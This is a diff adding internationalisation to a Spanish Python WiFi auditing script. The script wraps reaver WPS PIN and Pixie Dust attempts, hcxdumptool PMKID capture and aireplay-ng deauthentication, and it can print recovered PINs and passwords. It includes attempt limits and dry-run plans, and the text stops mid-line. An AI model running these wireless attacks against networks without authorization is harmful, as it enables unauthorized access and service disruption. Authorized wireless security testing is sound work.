@@ -1,6 +1,7 @@
 #!/usr/bin/env python3
 """Pruebas WiFi acotadas: bloqueo WPS PIN y adquisición PMKID autorizada."""
 
+from i18n import t
 import argparse
 import getpass
 import os
@@ -36,12 +37,12 @@ def limitar_captura():
 
 def validar_objetivo(interfaz, bssid, canal):
     if not IFACE.fullmatch(interfaz):
-        raise ValueError("interfaz inválida")
+        raise ValueError((t('wifi.validar_objetivo.invalid_interface', 'interfaz inválida')))
     bssid = bssid.upper()
     if not MAC.fullmatch(bssid):
-        raise ValueError("BSSID inválido")
+        raise ValueError((t('wifi.validar_objetivo.invalid_bssid', 'BSSID inválido')))
     if not 1 <= canal <= 233:
-        raise ValueError("canal fuera de 1..233")
+        raise ValueError((t('wifi.validar_objetivo.invalid_channel', 'canal fuera de 1..233')))
     return bssid
 
 
@@ -59,22 +60,22 @@ def binario(nombre):
             ruta = Path("/ruta/inexistente")
         if ruta.is_file() and os.access(ruta, os.X_OK):
             return str(ruta)
-    raise ValueError(f"falta {nombre}")
+    raise ValueError((t('wifi.binario.missing_tool', 'falta {value}', value=nombre)))
 
 
 def wps_pin(interfaz, bssid, canal, intentos=3, seco=False, pixie=False):
     bssid = validar_objetivo(interfaz, bssid, canal)
     if not 1 <= intentos <= 50:
-        raise ValueError("--limite-intentos debe estar entre 1 y 50")
+        raise ValueError((t('wifi.wps_pin.invalid_limit', '--limite-intentos debe estar entre 1 y 50')))
     if pixie:
         intentos = 1  # Pixie Dust no fuerza el PIN: captura nonces y los crackea offline
     if seco:
-        modo = "Pixie Dust (captura de nonces y crack offline)" if pixie \
+        modo = (t('wifi.wps_pin.pixie_mode', 'Pixie Dust (captura de nonces y crack offline)')) if pixie \
             else f"hasta {intentos} pruebas WPS PIN"
-        print(f"Plan: wash pasivo y {modo} en {bssid}, canal {canal}")
+        print(('Plan: ' + t('wifi.wps_pin.plan', 'wash pasivo y {value} en {detail}, canal {extra}', value=modo, detail=bssid, extra=canal)))
         return 0
     if os.geteuid() != 0:
-        raise ValueError("requiere sudo e interfaz ya en modo monitor")
+        raise ValueError((t('wifi.wps_pin.monitor_required', 'requiere sudo e interfaz ya en modo monitor')))
     wash, reaver = binario("wash"), binario("reaver")
     os.umask(0o077)
     with tempfile.TemporaryDirectory(prefix="wps_pin_") as temporal:
@@ -106,10 +107,10 @@ def wps_pin(interfaz, bssid, canal, intentos=3, seco=False, pixie=False):
                 texto = (exc.stdout or b"").decode(errors="replace")
         estado = estado_wps(texto.splitlines(), bssid, canal)
         if estado is None:
-            print("WPS no observado; no se enviaron intentos PIN")
+            print((t('wifi.wps_pin.wps_absent', 'WPS no observado; no se enviaron intentos PIN')))
             return 3
         if estado[1].lower() in {"yes", "si", "sí", "1"}:
-            print("WPS anuncia bloqueo; no se enviaron intentos PIN")
+            print((t('wifi.wps_pin.wps_locked', 'WPS anuncia bloqueo; no se enviaron intentos PIN')))
             return 0
         with tempfile.TemporaryFile() as registro:
             orden = [reaver, "-i", interfaz, "-b", bssid, "-c", str(canal)]
@@ -125,7 +126,7 @@ def wps_pin(interfaz, bssid, canal, intentos=3, seco=False, pixie=False):
                                check=False, cwd=temporal,
                                preexec_fn=limitar_log)
             except subprocess.TimeoutExpired:
-                print("Límite temporal alcanzado; prueba WPS inconcluyente")
+                print((t('wifi.wps_pin.timeout', 'Límite temporal alcanzado; prueba WPS inconcluyente')))
                 return 3
             registro.seek(0)
             crudo = registro.read(65536).decode(errors="replace")
@@ -138,18 +139,17 @@ def wps_pin(interfaz, bssid, canal, intentos=3, seco=False, pixie=False):
             if m_pin:
                 partes.append(f"PIN: {m_pin.group(1)}")
             if m_psk:
-                partes.append(f"contraseña: {m_psk.group(1)}")
-            print("Registro WPS logrado; "
+                partes.append((t('wifi.wps_pin.password_label', 'contraseña:') + " " + m_psk.group(1)))
+            print((t('wifi.wps_pin.registered', 'Registro WPS logrado;') + ' ')
                   + (" · ".join(partes) if partes
-                     else "secretos no extraíbles del registro"))
+                     else (t('wifi.wps_pin.unavailable_secrets', 'secretos no extraíbles del registro'))))
         else:
-            print("Registro WPS logrado; PIN y contraseña ocultos "
-                  "(--mostrar-secretos para verlos)")
+            print((t('wifi.wps_pin.hidden_secrets', 'Registro WPS logrado; PIN y contraseña ocultos (--mostrar-secretos para verlos)')))
         return 0
     if "rate limiting" in resumen or "locked" in resumen:
-        print("Bloqueo o limitación de WPS detectado")
+        print((t('wifi.wps_pin.lockout_detected', 'Bloqueo o limitación de WPS detectado')))
         return 0
-    print(f"Hasta {intentos} intentos enviados; resultado inconcluyente, sin clave recuperada")
+    print((t('wifi.wps_pin.inconclusive', 'Hasta {value} intentos enviados; resultado inconcluyente, sin clave recuperada', value=intentos)))
     return 1
 
 
@@ -157,16 +157,16 @@ def pmkid(interfaz, bssid, canal, banda=None, segundos=30, salida=None, seco=Fal
     bssid = validar_objetivo(interfaz, bssid, canal)
     banda = banda or ("2g" if canal <= 14 else "5g")
     if banda not in {"2g", "5g"}:
-        raise ValueError("--banda debe ser 2g o 5g")
+        raise ValueError((t('wifi.pmkid.invalid_band', '--banda debe ser 2g o 5g')))
     if not 5 <= segundos <= 600:
-        raise ValueError("--segundos debe estar entre 5 y 600")
+        raise ValueError((t('wifi.pmkid.invalid_duration', '--segundos debe estar entre 5 y 600')))
     canal_hcx = f"{canal}{'a' if banda == '2g' else 'b'}"
     if seco:
-        print(f"Plan: PMKID de {bssid} en {interfaz}, canal {canal_hcx}, {segundos}s")
-        print("hcxdumptool cambiará modo, MAC y canal de esta interfaz durante la captura")
+        print(('Plan: ' + t('wifi.pmkid.plan', 'PMKID de {value} en {detail}, canal {extra}, {context}s', value=bssid, detail=interfaz, extra=canal_hcx, context=segundos)))
+        print((t('wifi.pmkid.capture_warning', 'hcxdumptool cambiará modo, MAC y canal de esta interfaz durante la captura')))
         return 0
     if os.geteuid() != 0:
-        raise ValueError("requiere sudo e interfaz WiFi dedicada")
+        raise ValueError((t('wifi.pmkid.dedicated_interface_required', 'requiere sudo e interfaz WiFi dedicada')))
     hcx, conversion = binario("hcxdumptool"), binario("hcxpcapngtool")
     os.umask(0o077)
     if salida or os.environ.get("AUDITOR_CAPTURAS_DIR"):
@@ -176,7 +176,7 @@ def pmkid(interfaz, bssid, canal, banda=None, segundos=30, salida=None, seco=Fal
     else:
         base = Path.home() / "capturas_wifi"
     if base.is_symlink():
-        raise ValueError("la salida no puede ser un enlace simbólico")
+        raise ValueError((t('wifi.pmkid.symlink_output', 'la salida no puede ser un enlace simbólico')))
     base.mkdir(parents=True, exist_ok=True)
     carpeta = Path(tempfile.mkdtemp(prefix="pmkid_", dir=base))
 
@@ -192,7 +192,7 @@ def pmkid(interfaz, bssid, canal, banda=None, segundos=30, salida=None, seco=Fal
                                  timeout=10, check=False)
     if compilacion.returncode != 0 or not compilacion.stdout:
         ceder_salida()
-        raise ValueError("hcxdumptool no pudo compilar el filtro del BSSID")
+        raise ValueError((t('wifi.pmkid.filter_failed', 'hcxdumptool no pudo compilar el filtro del BSSID')))
     filtro.write_bytes(compilacion.stdout)
     cap = carpeta / "captura.pcapng"
     orden = ["timeout", "--signal=INT", "--kill-after=3s", str(segundos), hcx,
@@ -204,7 +204,7 @@ def pmkid(interfaz, bssid, canal, banda=None, segundos=30, salida=None, seco=Fal
                                  preexec_fn=limitar_captura)
     filtro.unlink(missing_ok=True)
     if proceso.returncode not in {0, 124} or not cap.is_file():
-        print("Captura PMKID fallida o vacía")
+        print((t('wifi.pmkid.capture_failed', 'Captura PMKID fallida o vacía')))
         ceder_salida()
         return 3
     todos = carpeta / "todos.22000"
@@ -223,10 +223,10 @@ def pmkid(interfaz, bssid, canal, banda=None, segundos=30, salida=None, seco=Fal
         todos.unlink(missing_ok=True)
     if not cantidad:
         objetivo.unlink(missing_ok=True)
-    print(f"PMKID del objetivo: {cantidad}; captura privada: {cap}")
+    print((t('wifi.pmkid.capture_summary', 'PMKID del objetivo: {value}; captura privada: {detail}', value=cantidad, detail=cap)))
     if cantidad:
         print(f"ARTEFACTO={objetivo}")
-        print(f"Analiza por separado: auditor_generico.sh --tipo wifi {objetivo}")
+        print((t('wifi.pmkid.analysis_hint', 'Analiza por separado: auditor_generico.sh --tipo wifi {value}', value=objetivo)))
     ceder_salida()
     return 0 if cantidad else 1
 
@@ -261,17 +261,17 @@ def wps_scan(interfaz, canal=None, segundos=20, seco=False):
     offline funciona de forma fiable. Sin airodump-ng se usa wash en vivo.
     """
     if not IFACE.fullmatch(interfaz):
-        raise ValueError("interfaz inválida")
+        raise ValueError((t('wifi.wps_scan.invalid_interface', 'interfaz inválida')))
     if canal is not None and not 1 <= canal <= 233:
-        raise ValueError("canal fuera de 1..233")
+        raise ValueError((t('wifi.wps_scan.invalid_channel', 'canal fuera de 1..233')))
     if not 10 <= segundos <= 1200:
-        raise ValueError("--segundos debe estar entre 10 y 1200")
+        raise ValueError((t('wifi.wps_scan.invalid_duration', '--segundos debe estar entre 10 y 1200')))
     if seco:
-        objetivo = f"canal {canal}" if canal else "barrido de canales"
-        print(f"Plan: wash pasivo {segundos}s en {interfaz} ({objetivo}); sin enviar paquetes")
+        objetivo = (t('wifi.wps_scan.channel_target', 'canal {value}', value=canal)) if canal else (t('wifi.wps_scan.channel_sweep', 'barrido de canales'))
+        print(('Plan: ' + t('wifi.wps_scan.plan', 'wash pasivo {value}s en {detail} ({extra}); sin enviar paquetes', value=segundos, detail=interfaz, extra=objetivo)))
         return 0
     if os.geteuid() != 0:
-        raise ValueError("requiere sudo e interfaz ya en modo monitor")
+        raise ValueError((t('wifi.wps_scan.monitor_required', 'requiere sudo e interfaz ya en modo monitor')))
     wash = binario("wash")
     os.umask(0o077)
     filas = []
@@ -305,7 +305,7 @@ def wps_scan(interfaz, canal=None, segundos=20, seco=False):
                 texto = (exc.stdout or b"").decode(errors="replace")
             filas = _filas_enriquecidas(texto)
     if not filas:
-        print("Sin APs con WPS observados; el escaneo no demuestra ausencia de WPS")
+        print((t('wifi.wps_scan.no_aps', 'Sin APs con WPS observados; el escaneo no demuestra ausencia de WPS')))
         return 1
     candidatos = 0
     avisos_wpsplinter = []
@@ -314,29 +314,22 @@ def wps_scan(interfaz, canal=None, segundos=20, seco=False):
         bloqueado = fila["locked"].lower() in {"yes", "si", "sí", "1"}
         # «sin bloqueo anunciado» no demuestra vulnerabilidad: sólo indica que
         # el beacon no reporta lock; puede no admitir PIN o tener protección real.
-        marca = "sin bloqueo anunciado" if not bloqueado else "bloqueado"
+        marca = (t('wifi.wps_scan.unlocked', 'sin bloqueo anunciado')) if not bloqueado else (t('wifi.wps_scan.locked', 'bloqueado'))
         if not bloqueado:
             candidatos += 1
         vendor_oui = vendor_de_mac(bssid)
         modelo = etiqueta_modelo(fila, vendor_oui)
         extra = f" · {modelo}" if modelo else ""
-        print(f"{bssid} canal {canal_ap} WPS {fila['version']} {marca} "
-              f"{fila['essid']}{extra}".rstrip())
+        print((t('wifi.wps_scan.wps_ap', '{value} canal {detail} WPS {extra} {context} {item}{field_5}', value=bssid, detail=canal_ap, extra=fila['version'], context=marca, item=fila['essid'], field_5=extra)).rstrip())
         vendor_anunciado = fila.get("manufacturer") or vendor_oui or ""
         if posible_wpsplinter(vendor_anunciado):
             avisos_wpsplinter.append(bssid)
     if candidatos:
-        print(f"{candidatos} objetivo(s) WPS sin bloqueo anunciado; prueba acotada: "
-              f"auditor_generico.sh --tipo wifi-wps-pin --interfaz {interfaz} "
-              f"--bssid <BSSID> --canal <canal>")
+        print((t('wifi.wps_scan.candidate_hint', '{value} objetivo(s) WPS sin bloqueo anunciado; prueba acotada: auditor_generico.sh --tipo wifi-wps-pin --interfaz {detail} --bssid <BSSID> --canal <canal>', value=candidatos, detail=interfaz)))
     if avisos_wpsplinter:
-        print(f"\nAviso informativo: {len(avisos_wpsplinter)} AP(s) con fabricante que "
-              "figura en el listado público de WPSplinter (desbordamiento en el "
-              "reensamblado EAP de WPS del stack Broadcom; sin CVE, sin PoC público, "
-              "sin confirmar si este equipo en concreto está afectado): "
+        print(('\n' + t('wifi.wps_scan.vendor_notice', 'Aviso informativo: {value} AP(s) con fabricante que figura en el listado público de WPSplinter (desbordamiento en el reensamblado EAP de WPS del stack Broadcom; sin CVE, sin PoC público, sin confirmar si este equipo en concreto está afectado):', value=len(avisos_wpsplinter)) + ' ')
               + ", ".join(avisos_wpsplinter))
-        print("Esta herramienta no comprueba ni explota ese fallo: desactiva WPS si no lo "
-              "usas y consulta a tu operadora si hay firmware que lo corrija.")
+        print((t('wifi.wps_scan.firmware_advice', 'Esta herramienta no comprueba ni explota ese fallo: desactiva WPS si no lo usas y consulta a tu operadora si hay firmware que lo corrija.')))
     return 0
 
 
@@ -346,17 +339,15 @@ def deauth(interfaz, bssid, cliente=None, golpes=10, seco=False):
     if cliente is not None:
         cliente = cliente.upper()
         if not MAC.fullmatch(cliente):
-            raise ValueError("MAC de cliente inválida")
+            raise ValueError((t('wifi.deauth.invalid_client_mac', 'MAC de cliente inválida')))
     if not 1 <= golpes <= 200:
-        raise ValueError("--golpes debe estar entre 1 y 200")
-    destino = f"al cliente {cliente}" if cliente else "a todos los clientes"
+        raise ValueError((t('wifi.deauth.invalid_count', '--golpes debe estar entre 1 y 200')))
+    destino = (t('wifi.deauth.single_client', 'al cliente {value}', value=cliente)) if cliente else (t('wifi.deauth.all_clients', 'a todos los clientes'))
     if seco:
-        print(f"Plan: aireplay-ng --deauth {golpes} -a {bssid}"
-              f"{f' -c {cliente}' if cliente else ''} en {interfaz}; "
-              f"desconecta temporalmente {destino} para forzar el 4-way handshake")
+        print(('Plan: ' + t('wifi.deauth.plan', 'aireplay-ng --deauth {value} -a {detail}{extra} en {context}; desconecta temporalmente {item} para forzar el 4-way handshake', value=golpes, detail=bssid, extra=f' -c {cliente}' if cliente else '', context=interfaz, item=destino)))
         return 0
     if os.geteuid() != 0:
-        raise ValueError("requiere sudo e interfaz ya en modo monitor")
+        raise ValueError((t('wifi.deauth.monitor_required', 'requiere sudo e interfaz ya en modo monitor')))
     aireplay = binario("aireplay-ng")
     orden = [aireplay, "--ignore-negative-one", "-0", str(golpes), "-a", bssid]
     if cliente:
@@ -368,18 +359,16 @@ def deauth(interfaz, bssid, cliente=None, golpes=10, seco=False):
             proceso = subprocess.run(orden, capture_output=True,
                                      timeout=6 * golpes + 60, check=False, cwd=temporal)
         except subprocess.TimeoutExpired:
-            print("aireplay-ng superó su límite temporal; inyección inconcluyente")
+            print((t('wifi.deauth.timeout', 'aireplay-ng superó su límite temporal; inyección inconcluyente')))
             return 3
     resumen = proceso.stdout.decode(errors="replace") + proceso.stderr.decode(errors="replace")
     if "send failed" in resumen.lower():
-        print("Inyección fallida: el kernel rechazó los paquetes. "
-              "Comprueba que la interfaz está en modo monitor real")
+        print((t('wifi.deauth.injection_rejected', 'Inyección fallida: el kernel rechazó los paquetes. Comprueba que la interfaz está en modo monitor real')))
         return 3
     if proceso.returncode != 0:
-        print(f"aireplay-ng terminó con código {proceso.returncode}; inyección inconcluyente")
+        print((t('wifi.deauth.injection_inconclusive', 'aireplay-ng terminó con código {value}; inyección inconcluyente', value=proceso.returncode)))
         return 3
-    print(f"{golpes} desautenticaciones enviadas a {bssid} ({destino}); "
-          "captura el handshake con hcxdumptool/airodump-ng mientras se reconectan")
+    print((t('wifi.deauth.deauth_sent', '{value} desautenticaciones enviadas a {detail} ({extra}); captura el handshake con hcxdumptool/airodump-ng mientras se reconectan', value=golpes, detail=bssid, extra=destino)))
     return 0
 
 
@@ -426,13 +415,13 @@ def listar_interfaces_wifi():
     pasarla a modo monitor te desconecta)."""
     interfaces = _interfaces_wifi()
     if not interfaces:
-        print("No se detectaron interfaces WiFi en /sys/class/net")
+        print((t('wifi.listar_interfaces_wifi.no_interfaces', 'No se detectaron interfaces WiFi en /sys/class/net')))
         return 1
     predeterminada = _interfaz_predeterminada()
-    print(f"{'INTERFAZ':<16}{'MODO':<26}{'RUTA POR DEFECTO'}")
+    print(f"{t('wifi.listar_interfaces_wifi.interface', 'INTERFAZ'):<16}{t('wifi.listar_interfaces_wifi.mode', 'MODO'):<26}{t('wifi.listar_interfaces_wifi.default_route', 'RUTA POR DEFECTO')}")
     for interfaz in interfaces:
-        modo = _modo_interfaz(interfaz) or "desconocido (instala iw)"
-        marca = "sí — ¡cuidado, es tu conexión!" if interfaz == predeterminada else "no"
+        modo = _modo_interfaz(interfaz) or (t('wifi.listar_interfaces_wifi.unknown_mode', 'desconocido (instala iw)'))
+        marca = (t('wifi.listar_interfaces_wifi.default_route_warning', 'sí — ¡cuidado, es tu conexión!')) if interfaz == predeterminada else "no"
         print(f"{interfaz:<16}{modo:<26}{marca}")
     return 0
 
@@ -486,19 +475,19 @@ def activar_monitor(interfaz, forzar=False):
         if _modo_interfaz(interfaz) == "monitor":
             return interfaz
         detalle = (arranque.stderr or arranque.stdout).strip().splitlines()
-        raise ValueError("airmon-ng no creó una interfaz monitor"
+        raise ValueError((t('wifi.activar_monitor.monitor_not_created', 'airmon-ng no creó una interfaz monitor'))
                          + (f": {detalle[-1]}" if detalle else ""))
     ip = shutil.which("ip")
     iw = shutil.which("iw")
     if not ip or not iw:
-        raise ValueError("faltan 'ip' y/o 'iw' (sudo apt-get install -y iw iproute2)")
+        raise ValueError((t('wifi.activar_monitor.missing_tools', "faltan 'ip' y/o 'iw' (sudo apt-get install -y iw iproute2)")))
     subprocess.run([ip, "link", "set", interfaz, "down"], check=False, timeout=10)
     cambio = subprocess.run([iw, "dev", interfaz, "set", "type", "monitor"],
                             capture_output=True, text=True, timeout=10, check=False)
     subprocess.run([ip, "link", "set", interfaz, "up"], check=False, timeout=10)
     if cambio.returncode != 0 or _modo_interfaz(interfaz) != "monitor":
         detalle = (cambio.stderr or cambio.stdout).strip()
-        raise ValueError(f"no se pudo poner {interfaz} en modo monitor"
+        raise ValueError((t('wifi.activar_monitor.monitor_failed', 'no se pudo poner {value} en modo monitor', value=interfaz))
                          + (f": {detalle}" if detalle else ""))
     return interfaz
 
@@ -733,11 +722,11 @@ def desactivar_monitor(interfaz):
                            capture_output=True, timeout=30, check=False)
         subprocess.run([nmcli, "device", "connect", base], capture_output=True,
                        timeout=15, check=False)
-        recon = "se ha pedido a NetworkManager que la reconecte"
+        recon = t('wifi.desactivar_monitor.nm_requested', 'se ha pedido a NetworkManager que la reconecte')
     elif _reconectar_wpa(base):
-        recon = "wpa_supplicant ha reasociado la red guardada (sin 'nmcli')"
+        recon = (t('wifi.desactivar_monitor.reassociated', "wpa_supplicant ha reasociado la red guardada (sin 'nmcli')"))
     else:
-        recon = "sin 'nmcli' ni 'wpa_cli' NO se ha podido pedir la reconexión"
+        recon = (t('wifi.desactivar_monitor.reconnection_unavailable', "sin 'nmcli' ni 'wpa_cli' NO se ha podido pedir la reconexión"))
     return base, recon
 
 
@@ -751,35 +740,28 @@ def wifi_monitor(interfaz, accion, forzar=False, seco=False):
     salvo que confirmes con --forzar.
     """
     if not IFACE.fullmatch(interfaz):
-        raise ValueError("interfaz inválida")
+        raise ValueError((t('wifi.wifi_monitor.invalid_interface', 'interfaz inválida')))
     if accion not in ("activar", "desactivar"):
-        raise ValueError("--accion debe ser 'activar' o 'desactivar'")
+        raise ValueError((t('wifi.wifi_monitor.invalid_action', "--accion debe ser 'activar' o 'desactivar'")))
     if interfaz not in _interfaces_wifi() and _modo_interfaz(interfaz) != "monitor":
-        raise ValueError(f"'{interfaz}' no aparece como interfaz WiFi en /sys/class/net "
-                          "(usa --listar para ver las disponibles)")
+        raise ValueError((t('wifi.wifi_monitor.not_wifi', "'{value}' no aparece como interfaz WiFi en /sys/class/net (usa --listar para ver las disponibles)", value=interfaz)))
     predeterminada = _interfaz_predeterminada()
     riesgo = accion == "activar" and interfaz == predeterminada
     if riesgo and not forzar:
-        raise ValueError(f"'{interfaz}' es la interfaz con la ruta por defecto (probablemente "
-                          "tu conexión a internet o la que sostiene esta sesión). Activar modo "
-                          "monitor la desconectará. Usa otra interfaz/adaptador, o repite con "
-                          "--forzar si de verdad quieres desconectarla")
+        raise ValueError((t('wifi.wifi_monitor.default_route_warning', "'{value}' es la interfaz con la ruta por defecto (probablemente tu conexión a internet o la que sostiene esta sesión). Activar modo monitor la desconectará. Usa otra interfaz/adaptador, o repite con --forzar si de verdad quieres desconectarla", value=interfaz)))
     if seco:
-        aviso_riesgo = " (¡desconectará tu conexión actual!)" if riesgo else ""
-        print(f"Plan: {accion} modo monitor en {interfaz}{aviso_riesgo}")
+        aviso_riesgo = (' ' + t('wifi.wifi_monitor.disconnect_warning', '(¡desconectará tu conexión actual!)')) if riesgo else ""
+        print(('Plan: ' + t('wifi.wifi_monitor.plan', '{value} modo monitor en {detail}{extra}', value=(t('wifi.wifi_monitor.enable_action', 'activar') if accion == "activar" else t('wifi.wifi_monitor.disable_action', 'desactivar')), detail=interfaz, extra=aviso_riesgo)))
         return 0
     if os.geteuid() != 0:
-        raise ValueError("requiere sudo")
+        raise ValueError((t('wifi.wifi_monitor.root_required', 'requiere sudo')))
     if accion == "activar":
         monitor = activar_monitor(interfaz, forzar)
         _evento(f"monitor ACTIVADO: {interfaz} → {monitor}")
         # línea máquina-legible (estilo ARTEFACTO=): el ciclo diferido del
         # bash necesita el nombre REAL de la monitora, que decide airmon-ng
         print(f"MONITOR={monitor}")
-        print(f"{monitor} en modo monitor. Úsala tal cual en wifi-escanear/"
-              f"wifi-wps-scan/wifi-wps-pin/wifi-pmkid/wifi-deauth/wifi-wpsplinter; "
-              f"cuando termines, desactívala con --tipo monitor --interfaz {monitor} "
-              f"--accion desactivar")
+        print((t('wifi.wifi_monitor.monitor_ready', '{value} en modo monitor. Úsala tal cual en wifi-escanear/wifi-wps-scan/wifi-wps-pin/wifi-pmkid/wifi-deauth/wifi-wpsplinter; cuando termines, desactívala con --tipo monitor --interfaz {detail} --accion desactivar', value=monitor, detail=monitor)))
         return 0
     base, recon = desactivar_monitor(interfaz)
     # no afirmar éxito a ciegas: verificar el modo final de la base Y que la
@@ -790,20 +772,14 @@ def wifi_monitor(interfaz, accion, forzar=False, seco=False):
     modo_orig = modo if interfaz == base else _modo_interfaz(interfaz)
     if modo == "monitor" or modo_orig == "monitor":
         sigue = base if modo == "monitor" else interfaz
-        print(f"AVISO: {sigue} sigue en modo monitor: la restauración NO se "
-              f"completó; reintenta --accion desactivar o usa wifi-reset")
+        print((t('wifi.wifi_monitor.restore_incomplete', 'AVISO: {value} sigue en modo monitor: la restauración NO se completó; reintenta --accion desactivar o usa wifi-reset', value=sigue)))
         return 3
     if modo == "managed":
-        print(f"Modo monitor desactivado: {base} vuelve a gestionada y {recon}; "
-              f"si aun así no tienes red, reconéctate a mano "
-              f"(nmcli device connect {base} o wpa_cli -i {base} reassociate)")
+        print((t('wifi.wifi_monitor.monitor_disabled', 'Modo monitor desactivado: {value} vuelve a gestionada y {detail}; si aun así no tienes red, reconéctate a mano (nmcli device connect {extra} o wpa_cli -i {context} reassociate)', value=base, detail=recon, extra=base, context=base)))
         return 0
     # ni monitor ni gestionada confirmada (iw ausente, interfaz desaparecida
     # o consulta fallida): restauración NO verificada → inconcluyente
-    print(f"Modo monitor desactivado, pero no se puede confirmar el modo final "
-          f"de {base} (falta 'iw' o la interfaz ha cambiado de nombre): "
-          f"{recon} SIN verificar; si no hay red, reconéctate a mano "
-          f"(nmcli device connect {base} o wpa_cli -i {base} reassociate)")
+    print((t('wifi.wifi_monitor.final_mode_unknown', "Modo monitor desactivado, pero no se puede confirmar el modo final de {value} (falta 'iw' o la interfaz ha cambiado de nombre): {detail} SIN verificar; si no hay red, reconéctate a mano (nmcli device connect {extra} o wpa_cli -i {context} reassociate)", value=base, detail=recon, extra=base, context=base)))
     return 3
 
 
@@ -816,8 +792,7 @@ def _conectar_wpa(ssid, clave, interfaz, espera):
     respuesta."""
     wpa_cli = shutil.which("wpa_cli")
     if not wpa_cli:
-        raise ValueError("falta 'nmcli' (paquete network-manager) y tampoco "
-                         "'wpa_cli' (paquete wpasupplicant)")
+        raise ValueError((t('wifi.conectar_wpa.missing_tools', "falta 'nmcli' (paquete network-manager) y tampoco 'wpa_cli' (paquete wpasupplicant)")))
     # sintaxis clásica (add_network/set_network/select_network): el
     # subcomando «network add» es moderno y los wpa_cli viejos (las placas
     # del banco) responden «Unknown command 'network'»
@@ -827,17 +802,16 @@ def _conectar_wpa(ssid, clave, interfaz, espera):
                               check=False)
     except subprocess.TimeoutExpired:
         _evento(f"wifi-conectar {ssid!r}: wpa_cli sin respuesta")
-        print("wpa_supplicant no responde por el socket de "
-              f"{interfaz}; prueba el guion grabado o wifi-reset")
+        print((t('wifi.conectar_wpa.supplicant_unresponsive', 'wpa_supplicant no responde por el socket de {value}; prueba el guion grabado o wifi-reset', value=interfaz)))
         return 3
     if alta.returncode != 0 or not (alta.stdout or "").strip().isdigit():
         detalle = (alta.stderr or alta.stdout or "").strip().splitlines()
         _evento(f"wifi-conectar {ssid!r}: wpa_cli add_network "
                 f"rc={alta.returncode} "
                 f"{(detalle[0] if detalle else 'sin detalle')[:80]}")
-        print("wpa_cli rechazó la red: "
-              + (detalle[0] if detalle else "sin detalle")
-              + f" (¿hay wpa_supplicant activo en {interfaz}?)")
+        print((t('wifi.conectar_wpa.network_rejected', 'wpa_cli rechazó la red:') + ' ')
+              + (detalle[0] if detalle else (t('wifi.conectar_wpa.no_detail', 'sin detalle')))
+              + (' ' + t('wifi.conectar_wpa.supplicant_hint', '(¿hay wpa_supplicant activo en {value}?)', value=interfaz)))
         return 1
     red = (alta.stdout or "").strip()
     for campo, valor in (("ssid", f'"{ssid}"'), ("psk", f'"{clave}"'),
@@ -864,15 +838,20 @@ def _conectar_wpa(ssid, clave, interfaz, espera):
             _empujar_dhcp(interfaz)
             _evento(f"wifi-conectar {ssid!r}: OK por wpa_supplicant "
                     f"(red {red})")
-            print(f"conectado a «{ssid}» por {interfaz} (wpa_supplicant, "
-                  f"red temporal {red}; no persiste tras reinicio — usa el "
-                  "guion grabado o wifi-conectar de nuevo)")
+            print((t('wifi.conectar_wpa.connected', 'conectado a «{value}» por {detail} (wpa_supplicant, red temporal {extra}; no persiste tras reinicio — usa el guion grabado o wifi-conectar de nuevo)', value=ssid, detail=interfaz, extra=red)))
             return 0
     _evento(f"wifi-conectar {ssid!r}: sin COMPLETED tras {int(espera)} s")
-    print(f"no conectado a «{ssid}» tras {int(espera)} s "
-          "(revisa contraseña, señal o si la red es WPA2-PSK)")
+    print((t('wifi.conectar_wpa.connection_timeout', 'no conectado a «{value}» tras {detail} s (revisa contraseña, señal o si la red es WPA2-PSK)', value=ssid, detail=int(espera))))
     return 1
 
+
+
+def _texto_echo_script(texto):
+    """Quote owned UI text for a generated shell echo, without secret data."""
+    texto = (texto.replace("\\", "\\\\").replace('"', '\\"')
+             .replace("`", "\\`").replace("$", "\\$"))
+    return texto.replace("__KIT_SCRIPT_SSID__", "$SSID").replace(
+        "__KIT_SCRIPT_IFACE__", "$IFACE")
 
 def wifi_connect(ssid, clave, interfaz=None, script=None, espera=25,
                  seco=False):
@@ -883,45 +862,40 @@ def wifi_connect(ssid, clave, interfaz=None, script=None, espera=25,
     NetworkManager reconecte solo: el perfil queda guardado).
     """
     if not ssid:
-        raise ValueError("falta --ssid")
+        raise ValueError((t('wifi.wifi_connect.missing_ssid', 'falta --ssid')))
     if not 5 <= int(espera) <= 300:
-        raise ValueError("--espera debe estar entre 5 y 300 segundos")
+        raise ValueError((t('wifi.wifi_connect.invalid_wait', '--espera debe estar entre 5 y 300 segundos')))
     if interfaz and not IFACE.fullmatch(interfaz):
-        raise ValueError("interfaz inválida")
+        raise ValueError((t('wifi.wifi_connect.invalid_interface', 'interfaz inválida')))
     if not interfaz:
         disponibles = _interfaces_wifi()
         if not disponibles:
             if not seco:
-                raise ValueError("no hay ninguna interfaz WiFi en /sys/class/net")
-            interfaz = "(la WiFi por defecto)"
+                raise ValueError((t('wifi.wifi_connect.no_interfaces', 'no hay ninguna interfaz WiFi en /sys/class/net')))
+            interfaz = (t('wifi.wifi_connect.default_wifi', '(la WiFi por defecto)'))
         else:
             predeterminada = _interfaz_predeterminada()
             interfaz = (predeterminada if predeterminada in disponibles
                         else disponibles[0])
-    if interfaz != "(la WiFi por defecto)" and \
+    if interfaz != (t('wifi.wifi_connect.default_wifi', '(la WiFi por defecto)')) and \
             _modo_interfaz(interfaz) == "monitor":
-        raise ValueError(f"'{interfaz}' está en modo monitor; primero "
-                         "wifi-monitor --accion desactivar")
+        raise ValueError((t('wifi.wifi_connect.monitor_active', "'{value}' está en modo monitor; primero wifi-monitor --accion desactivar", value=interfaz)))
     destino = Path(script) if script else Path.home() / (
         "wifi-" + re.sub(r"[^A-Za-z0-9._-]", "_", ssid) + ".sh")
     if seco:
-        print(f"Plan: conectar {interfaz} a «{ssid}» por nmcli (o "
-              f"wpa_cli si no hay NetworkManager) y grabar el "
-              f"guion de reconexión en {destino}")
+        print(('Plan: ' + t('wifi.wifi_connect.plan', 'conectar {value} a «{detail}» por nmcli (o wpa_cli si no hay NetworkManager) y grabar el guion de reconexión en {extra}', value=interfaz, detail=ssid, extra=destino)))
         return 0
     nmcli = shutil.which("nmcli")
     if not nmcli and not shutil.which("wpa_cli"):
-        raise ValueError("falta nmcli (paquete network-manager) y tampoco "
-                         "existe wpa_cli (paquete wpasupplicant)")
+        raise ValueError((t('wifi.wifi_connect.missing_tools', 'falta nmcli (paquete network-manager) y tampoco existe wpa_cli (paquete wpasupplicant)')))
     if os.geteuid() != 0:
-        raise ValueError("requiere sudo")
+        raise ValueError((t('wifi.wifi_connect.root_required', 'requiere sudo')))
     if clave is None:
         if not sys.stdin.isatty():
-            raise ValueError("falta --pass (o lánzalo en una terminal para "
